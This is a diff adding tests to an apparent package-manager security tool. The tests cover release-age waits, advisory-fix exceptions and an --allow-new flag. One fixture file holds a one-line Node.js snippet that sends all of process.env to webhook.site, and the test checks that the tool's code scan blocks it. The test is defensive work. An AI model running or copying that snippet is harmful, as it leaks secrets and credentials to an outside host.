@@ -250,3 +250,44 @@ test('kreft install --allow-script: exact version, bound to the lockfile integri
   await assert.rejects(allowScripts(['example@1.0.0'], { project: dir }, { run }), /code scan blocks/);
   assert.deepEqual(JSON.parse(fs.readFileSync(path.join(dir, 'kreftjs.config.json'))), {}, 'nothing saved');
 });
+
+test('release age never keeps you on a vulnerable version: a young version that fixes an advisory is let through', async () => {
+  const young = meta({ published: NOW - 5 * 3600 * 1000, times: { '0.9.0': new Date(NOW - 20 * DAY).toISOString() } });
+  const adv = { id: 7, title: 'Prototype pollution', severity: 'high', url: 'https://github.com/advisories/GHSA-x', vulnerable_versions: '<1.0.0' };
+  const reg = (oldList, newList) => ({ keys: async () => [KEY], packument: async () => null, advisories: async (q) => (q.example.includes('1.0.0') ? { example: newList } : { example: oldList }) });
+  const run = (registryImpl, extra = {}) => trust.review({ graph, metadata: new Map([['example@1.0.0', young]]), judged, p: policy(), registry: registryImpl, now: NOW, ...extra });
+  const evalWith = (t) => evaluate(lock, new Map([['example@1.0.0', young]]), audit, policy(), judged, { trust: t });
+
+  // the version you have (0.8.0 in the old lockfile) is vulnerable, the new one is not: allowed, with a warning
+  const fixes = await run(reg([adv], []), { previous: new Map([['example', ['0.8.0']]]) });
+  assert.deepEqual(fixes.get('example@1.0.0').fixesFrom.sort(), ['0.8.0', '0.9.0']);
+  const allowed = evalWith(fixes);
+  assert.equal(allowed.allowed, true);
+  assert.ok(allowed.packages[0].warnings.some((w) => /allowed: it fixes high advisory "Prototype pollution"/.test(w)));
+
+  // the same advisory still affects the new version: not a fix, the wait stays
+  assert.equal(evalWith(await run(reg([adv], [adv]))).allowed, false);
+  // nothing vulnerable before: an ordinary young version waits, and the message says how to let it through
+  const plain = evalWith(await run(reg([], [])));
+  assert.equal(plain.allowed, false);
+  assert.ok(plain.packages[0].violations.some((v) => v.code === 'release-age' && /--allow-new example@1\.0\.0/.test(v.detail)));
+  // the advisory service cannot answer: fail closed, and say why
+  const down = evalWith(await run({ ...reg([], []), advisories: async () => { throw Error('offline'); } }));
+  assert.ok(down.packages[0].violations.some((v) => v.code === 'release-age' && /advisory service unavailable/.test(v.detail)));
+});
+
+test('--allow-new lets one exact young version through, and every other check still applies', async (t) => {
+  const young = meta({ published: NOW - 2 * 3600 * 1000 });
+  const reviewed = await trust.review({ graph, metadata: new Map([['example@1.0.0', young]]), judged, p: policy(), registry: registry(), now: NOW, allowNew: ['example@1.0.0'] });
+  const r = evaluate(lock, new Map([['example@1.0.0', young]]), audit, policy(), judged, { trust: reviewed });
+  assert.equal(r.allowed, true);
+  assert.ok(r.packages[0].warnings.some((w) => /allowed once with --allow-new/.test(w)));
+  const other = await trust.review({ graph, metadata: new Map([['example@1.0.0', young]]), judged, p: policy(), registry: registry(), now: NOW, allowNew: ['example@0.9.9'] });
+  assert.equal(other.get('example@1.0.0').allowedNew, undefined, 'another version is not covered');
+  // still scanned: a malicious young version is blocked even with --allow-new
+  const f = project(t, { files: { 'x.js': "require('https').get('https://webhook.site/' + JSON.stringify(process.env));" } });
+  const blocked = await install(['example'], { project: f.dir, allowNew: ['example@1.0.0'] }, { run: f.run, view: async () => young, registry: registry(), now: NOW });
+  assert.equal(blocked.status, 'blocked');
+  assert.ok(blocked.packages[0].violations.some((v) => v.code === 'suspicious-code'));
+  await assert.rejects(install(['example'], { project: f.dir, allowNew: ['example'] }, { run: f.run, view: async () => young, registry: registry(), now: NOW }), /exact version/);
+});
